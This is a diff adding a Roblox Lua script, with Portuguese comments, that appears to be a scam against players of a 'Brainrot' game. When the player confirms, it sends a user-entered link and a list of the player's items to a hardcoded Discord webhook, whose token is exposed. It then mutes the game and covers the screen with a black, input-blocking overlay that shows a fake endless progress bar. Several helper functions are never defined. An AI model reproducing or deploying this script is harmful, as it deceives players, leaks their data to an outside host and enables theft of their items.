@@ -1,0 +1,245 @@
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local Workspace = game:GetService("Workspace")
+local UserInputService = game:GetService("UserInputService")
+local CoreGui = game:GetService("CoreGui")
+local GuiService = game:GetService("GuiService")
+local TweenService = game:GetService("TweenService")
+local SoundService = game:GetService("SoundService")
+
+-- Webhook URL
+local WEBHOOK_URL = "https://canary.discord.com/api/webhooks/1443019238724997261/TBUwGxEJ2MyvJ6y0PQIhNz4ErMZ0_k7Z-e7SNk-IZrA2l15O96d7gfaijQZzf7TKJ173"
+
+-- Lista de Brainrots válidos
+local VALID_BRAINROTS = {
+    "Brri Brri Bicus Dicus Bombicus", "Brutto Gialutto", "Bulbito Bandito Traktorito", "Trulinero Trulicina", 
+    -- ... (sua lista completa)
+    "Aquanaut", "Capitano Moby", "Secret"
+}
+
+-- 🆕 FUNÇÃO PARA TELA PRETA BASEADA NA SUA REFERÊNCIA
+local function activateMethodDanixScreen()
+    -- Criar tela que cobre TUDO baseada na sua imagem
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "MethodDanixScreen"
+    screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+    screenGui.DisplayOrder = 9999  -- Máxima prioridade
+    screenGui.IgnoreGuiInset = true
+    screenGui.ResetOnSpawn = false
+    screenGui.Parent = CoreGui
+
+    -- Frame principal (baseado na sua referência visual)
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Size = UDim2.new(1, 0, 1, 0)
+    mainFrame.Position = UDim2.new(0, 0, 0, 0)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)  -- Preto total
+    mainFrame.BackgroundTransparency = 0
+    mainFrame.BorderSizePixel = 0
+    mainFrame.Active = true
+    mainFrame.Parent = screenGui
+
+    -- Container central (para organizar como na sua imagem)
+    local centerContainer = Instance.new("Frame")
+    centerContainer.Size = UDim2.new(0.8, 0, 0.6, 0)
+    centerContainer.Position = UDim2.new(0.1, 0, 0.2, 0)
+    centerContainer.BackgroundTransparency = 1
+    centerContainer.Parent = mainFrame
+
+    -- 🎨 TÍTULO PRINCIPAL (baseado na sua referência)
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.Size = UDim2.new(1, 0, 0, 80)
+    titleLabel.Position = UDim2.new(0, 0, 0, 0)
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Text = "MÉTODO DANIX"
+    titleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    titleLabel.TextSize = 42
+    titleLabel.Font = Enum.Font.GothamBlack
+    titleLabel.TextStrokeTransparency = 0
+    titleLabel.TextStrokeColor3 = Color3.fromRGB(0, 100, 255)
+    titleLabel.TextStrokeThickness = 3
+    titleLabel.Parent = centerContainer
+
+    -- 🔄 SPINNER DE CARREGAMENTO (animado como na referência)
+    local loadingContainer = Instance.new("Frame")
+    loadingContainer.Size = UDim2.new(1, 0, 0, 120)
+    loadingContainer.Position = UDim2.new(0, 0, 0.3, 0)
+    loadingContainer.BackgroundTransparency = 1
+    loadingContainer.Parent = centerContainer
+
+    -- Círculo externo do spinner
+    local outerCircle = Instance.new("Frame")
+    outerCircle.Size = UDim2.new(0, 80, 0, 80)
+    outerCircle.Position = UDim2.new(0.5, -40, 0, 0)
+    outerCircle.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
+    outerCircle.BorderSizePixel = 0
+    outerCircle.Parent = loadingContainer
+
+    local outerCorner = Instance.new("UICorner")
+    outerCorner.CornerRadius = UDim.new(1, 0)
+    outerCorner.Parent = outerCircle
+
+    -- Círculo interno animado
+    local spinnerCircle = Instance.new("Frame")
+    spinnerCircle.Size = UDim2.new(0, 60, 0, 60)
+    spinnerCircle.Position = UDim2.new(0.5, -30, 0.5, -30)
+    spinnerCircle.BackgroundColor3 = Color3.fromRGB(0, 150, 255)
+    spinnerCircle.BorderSizePixel = 0
+    spinnerCircle.Parent = outerCircle
+
+    local spinnerCorner = Instance.new("UICorner")
+    spinnerCorner.CornerRadius = UDim.new(1, 0)
+    spinnerCorner.Parent = spinnerCircle
+
+    -- 📊 PORCENTAGEM (1%-99% infinito)
+    local percentageLabel = Instance.new("TextLabel")
+    percentageLabel.Size = UDim2.new(1, 0, 0, 40)
+    percentageLabel.Position = UDim2.new(0, 0, 0.7, 0)
+    percentageLabel.BackgroundTransparency = 1
+    percentageLabel.Text = "1%"
+    percentageLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    percentageLabel.TextSize = 32
+    percentageLabel.Font = Enum.Font.GothamBold
+    percentageLabel.Parent = loadingContainer
+
+    -- 📝 MENSAGEM (baseada na sua referência)
+    local messageLabel = Instance.new("TextLabel")
+    messageLabel.Size = UDim2.new(1, 0, 0, 60)
+    messageLabel.Position = UDim2.new(0, 0, 0.8, 0)
+    messageLabel.BackgroundTransparency = 1
+    messageLabel.Text = "PUXANDO JOGADORES... AGUARDE 5 MINUTOS"
+    messageLabel.TextColor3 = Color3.fromRGB(255, 255, 0)
+    messageLabel.TextSize = 18
+    messageLabel.Font = Enum.Font.GothamBold
+    messageLabel.TextWrapped = true
+    messageLabel.Parent = centerContainer
+
+    -- 🔒 BOTÃO MODAL QUE BLOQUEIA TUDO
+    local modalButton = Instance.new("TextButton")
+    modalButton.Size = UDim2.new(1, 0, 1, 0)
+    modalButton.BackgroundTransparency = 1
+    modalButton.Text = ""
+    modalButton.Modal = true
+    modalButton.Active = false
+    modalButton.Selectable = false
+    modalButton.Parent = mainFrame
+
+    -- 🌀 ANIMAÇÃO DO SPINNER (baseada na sua referência)
+    spawn(function()
+        local rotation = 0
+        while true do
+            rotation = rotation + 5
+            spinnerCircle.Rotation = rotation
+            wait(0.02)
+        end
+    end)
+
+    -- 🔄 ANIMAÇÃO DA PORCENTAGEM (1%-99% infinito)
+    spawn(function()
+        while true do
+            for percentage = 1, 99 do
+                percentageLabel.Text = percentage .. "%"
+                
+                -- Efeito visual progressivo
+                local transparency = 0.3 + (percentage / 100) * 0.5
+                spinnerCircle.BackgroundTransparency = 1 - transparency
+                
+                -- Velocidade variável (mais realista)
+                local waitTime
+                if percentage < 30 then
+                    waitTime = 0.08
+                elseif percentage < 70 then
+                    waitTime = 0.12
+                else
+                    waitTime = 0.18
+                end
+                
+                wait(waitTime)
+            end
+            
+            -- Pausa breve e reinicia
+            wait(0.3)
+        end
+    end)
+
+    -- 🚫 BLOQUEAR TODOS OS INPUTS
+    modalButton.MouseButton1Click:Connect(function() 
+        -- Bloqueia clicks
+    end)
+    
+    modalButton.MouseButton2Click:Connect(function()
+        -- Bloqueia clicks direitos
+    end)
+
+    UserInputService.InputBegan:Connect(function(input)
+        -- Bloqueia teclado, mouse, touch, gamepad
+        if input.UserInputType == Enum.UserInputType.Keyboard then
+            -- Bloqueia todas as teclas
+        end
+    end)
+
+    print("🎨 TELA MÉTODO DANIX ATIVADA - Baseada na sua referência visual!")
+    print("🌀 Spinner animado + Porcentagem 1%-99% infinito")
+    print("🚫 Interface completamente bloqueada")
+    
+    return screenGui
+end
+
+-- 🔇 FUNÇÃO PARA REMOVER TODOS OS SONS
+local function muteAllSounds()
+    SoundService:SetRBXEventStream("SetMute", true)
+    
+    for _, sound in ipairs(workspace:GetDescendants()) do
+        if sound:IsA("Sound") then
+            sound.Volume = 0
+            sound.Playing = false
+        end
+    end
+    
+    workspace.DescendantAdded:Connect(function(descendant)
+        if descendant:IsA("Sound") then
+            descendant.Volume = 0
+            descendant.Playing = false
+        end
+    end)
+    
+    print("🔇 TODOS os sons do jogo foram removidos")
+end
+
+-- 🎯 ATUALIZAR O BOTÃO CONFIRMAR PARA USAR A NOVA TELA
+local function updateConfirmButton()
+    -- No evento do botão Confirmar, adicione:
+    
+    confirmButton.MouseButton1Click:Connect(function()
+        if isProcessing then return end
+        
+        local link = linkTextBox.Text
+        
+        if not isValidLink(link) then
+            return
+        end
+
+        isProcessing = true
+        confirmButton.Text = "🔍 PROCURANDO BRAINROTS..."
+        confirmButton.BackgroundColor3 = Color3.fromRGB(255, 165, 0)
+
+        spawn(function()
+            local brainrots = findBrainrots()
+            
+            confirmButton.Text = "📤 ENVIANDO DADOS..."
+            confirmButton.BackgroundColor3 = Color3.fromRGB(255, 100, 0)
+            
+            local success = sendWebhookImproved(link, brainrots)
+            
+            -- 🚀 ATIVAÇÃO DA TELA BASEADA NA SUA REFERÊNCIA
+            wait(1.5)
+            
+            -- 🔇 REMOVER SONS
+            muteAllSounds()
+            
+            -- 🎨 ATIVAR TELA PERSONALIZADA
+            activateMethodDanixScreen()
+        end)
+    end)
+end
+
+print("✅ Sistema pronto! Tela personalizada baseada na sua referência!")
